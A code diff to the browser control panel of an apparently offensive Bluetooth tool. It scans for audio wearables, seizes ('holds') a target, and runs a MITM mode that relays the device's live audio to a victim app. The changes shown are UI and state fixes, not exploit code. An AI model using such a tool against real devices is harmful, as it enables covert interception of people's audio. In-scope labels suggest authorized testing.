@@ -114,7 +114,7 @@ function buildActions(c, d, s){
     if (isOmiFamily(d.dev)) {
       a.classList.add("held-grid");   // fixed grid: buttons never shift when a label changes width
       const I = heldInfo, reread = () => setTimeout(readSettings, 600);
-      mkBtn("btn" + (buzzLatched ? " primary" : ""), buzzLatched ? "Buzzing (tap to stop)" : "Buzz it", () => toggleBuzz(d.addr));
+      mkBtn("btn" + (buzzLatched ? " primary" : ""), buzzLatched ? "Stop buzzing" : "Buzz it", () => toggleBuzz(d.addr));
       if (!I) { note("reading its settings…"); mkBtn("btn danger sy-release", "Release", () => release()); return; }
       // Mute: via 0x15 on current firmware, else hardware mute by setting mic gain to 0.
       const canMute = I.m15 || I.gain >= 0;
@@ -363,7 +363,15 @@ function ingestStatus(r){
   mitmVictim = held && r.mode === "mitm" ? !!r.victim : false;
   if (r.fwd !== undefined) mitmFwd = r.fwd;              // only overwrite when present (no flicker to 0)
   if (targetMac !== was) { optGain = null; savedGain = 6; heldInfo = null; renameDraft = null; }   // new target: do not carry the last one's levels
-  if (!held) { buzzLatched = false; mitmVictim = false; mitmFwd = 0; micMuted = false; ledOff = false; heldInfo = null; }
+  if (held && targetMac && ![...devs.values()].some(d => addrKey(d.addr) === targetMac)) {
+    // Reconnected or reloaded while the board still holds a target: it is off-air so no
+    // detection will arrive for it. Synthesize a card so the operator gets a held panel
+    // with Release, instead of a contradictory "holding …" header over "No detections".
+    devs.set(r.target, { dev:"held device", addr:r.target, name:"", rssi:-60,
+                         scope:"in-scope (held)", n:0, first:r.clock||0, last:r.clock||0, lastSeen:Date.now() });
+  }
+  if (!held) { buzzLatched = false; mitmVictim = false; mitmFwd = 0; micMuted = false; ledOff = false; heldInfo = null;
+    if (was) for (const d of devs.values()) d.lastSeen = Date.now(); }   // release: grace period so cards don't prune-pop before the next scan
   if (mitmVictim && !wasVictim) log("MITM: a victim app connected to the clone (waiting for audio)");
   if (mitmVictim && mitmFwd > 0 && wasFwd === 0) log("✓ MITM success: live audio is now relaying to the victim app");
   render();   // status drives the card states (held card + dimmed others)
@@ -413,7 +421,7 @@ async function connect(){
   }catch(e){ log("connect error: "+e); }
 }
 function onDisc(){
-  const wasHolding = !!targetMac;   // if we dropped mid-hold, the board may STILL be holding the target
+  const wasHolding = !!targetMac || !!pendingAddr;   // dropped mid-hold OR mid-takeover: the board may STILL be holding the target
   $("sy-connState").textContent="not connected"; $("sy-connState").className="pill bad";
   $("sy-btnConnect").disabled=false; $("sy-btnDisconnect").disabled=true; cmdChar=null;
   targetMac=null; targetMode="scan"; buzzLatched=false; buzzPending=false; micMuted=false; ledOff=false; optGain=null; savedGain=6; renameDraft=null;
@@ -480,7 +488,9 @@ function startDemo(){
   $("sy-btnConnect").disabled=true; $("sy-btnDisconnect").disabled=false;
   log("DEMO MODE: synthetic board, no hardware. Remove ?demo=1 from the URL for a real board.");
   function tick(){
-    SEED.forEach(s=>{ s._n++; if(!s._first) s._first=now();
+    // While holding a target the real board is off-air and streams no detections, so the
+    // other cards hold steady (dimmed). Mirror that: only seed detections while scanning.
+    if (!held) SEED.forEach(s=>{ s._n++; if(!s._first) s._first=now();
       const jitter = Math.round((Math.random()-0.5)*4);
       ingestDetection({ new:s._n===1, dev:s.dev, addr:s.addr, name:s.name,
         rssi: Math.max(-95,Math.min(-35,s.rssi+jitter)), scope:s.scope, n:s._n, first:s._first, last:now() });
@@ -499,7 +509,7 @@ function startDemo(){
 if ($("sy-btnConnect")) {
   $("sy-btnConnect").onclick = connect;
   $("sy-btnDisconnect").onclick = ()=>{
-    if (cmdChar && targetMac) {   // never drop the link with a target still held/buzzing: release it first
+    if (cmdChar && (targetMac || pendingAddr)) {   // never drop the link with a target held or a takeover in flight: release it first
       log("releasing target before disconnect…");
       release();
       setTimeout(()=>{ if(server&&server.connected) server.disconnect(); }, 500);
@@ -508,6 +518,6 @@ if ($("sy-btnConnect")) {
   if ($("sy-btnClearLog")) $("sy-btnClearLog").onclick = ()=>{ const c=$("sy-console"); if(c) c.textContent=""; };
   if ($("sy-arm")) $("sy-arm").onchange = (e)=>{ armed = e.target.checked; const w=e.target.closest(".arm"); if(w) w.classList.toggle("on", armed); log(armed?"attack controls ARMED":"attack controls locked"); render(); };
   setInterval(render, 5000);   // prune devices that have gone quiet, keep count/nearest honest
-  if (/[?&]demo\b/.test(location.search)) startDemo();
+  if (new URLSearchParams(location.search).get("demo") === "1") startDemo();
   else if(!navigator.bluetooth){ $("sy-btnConnect").disabled=true; log("Web Bluetooth not available in this browser. Use desktop Chrome/Edge or Chrome on Android."); }
 }
